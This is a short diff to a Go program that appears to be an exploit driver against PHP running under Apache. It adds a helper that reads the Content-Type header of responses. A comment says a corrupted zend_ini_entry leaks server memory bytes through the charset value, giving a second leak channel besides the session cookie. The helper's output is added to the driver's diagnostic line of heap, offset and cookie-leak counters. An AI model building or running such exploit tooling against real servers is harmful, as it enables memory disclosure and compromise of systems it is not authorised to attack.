@@ -489,6 +489,26 @@ func cookieValue(raw []byte) []byte {
 	return v
 }
 
+// ctShort returns a bounded form of the response Content-Type header. A
+// corrupted zend_ini_entry is echoed by Apache as
+// "text/html; charset=<value bytes>", so this is a second leak channel that is
+// independent of the session cookie.
+func ctShort(raw []byte) string {
+	s := string(raw)
+	i := strings.Index(s, "Content-Type: ")
+	if i < 0 {
+		return ""
+	}
+	rest := s[i+len("Content-Type: "):]
+	if j := strings.Index(rest, "\r\n"); j >= 0 {
+		rest = rest[:j]
+	}
+	if len(rest) > 72 {
+		rest = rest[:72]
+	}
+	return rest
+}
+
 // cookieName returns the cookie name the server answered with, which tells
 // whether the session name matches the one the driver sends.
 func cookieName(raw []byte) string {
@@ -772,8 +792,8 @@ func main() {
 			}
 			fmt.Printf("cookie_prefix=%q pcname=%q ccname=%q\n", ck[:n], cookieName(praw), cookieName(craw))
 		}
-		fmt.Printf("pair=%d ka=%v huge=%dM n=%d prod=%d cons=%d cookie=%d mode=%#x hits=%d %s cname=%q ulen=%#x foff=%d fsize=%d pvlen=%d fill=%d ckx=%d cklen=%d parts=%d nonhex=%d",
-			p, *keepalive, huge, cnt, pstat, cstat, len(ck), base, hits, tag, cookieName(craw), ulen, foff, fileSize, pvLen, fillN, len(cookieExtra), len(cookieSession), fileParts, nonHex)
+		fmt.Printf("pair=%d ka=%v huge=%dM n=%d prod=%d cons=%d cookie=%d mode=%#x hits=%d %s cname=%q ct=%q pct=%q ulen=%#x foff=%d fsize=%d pvlen=%d fill=%d ckx=%d cklen=%d parts=%d nonhex=%d",
+			p, *keepalive, huge, cnt, pstat, cstat, len(ck), base, hits, tag, cookieName(craw), ctShort(craw), ctShort(praw), ulen, foff, fileSize, pvLen, fillN, len(cookieExtra), len(cookieSession), fileParts, nonHex)
 		if perr != nil {
 			fmt.Printf(" perr=%v", perr)
 		}
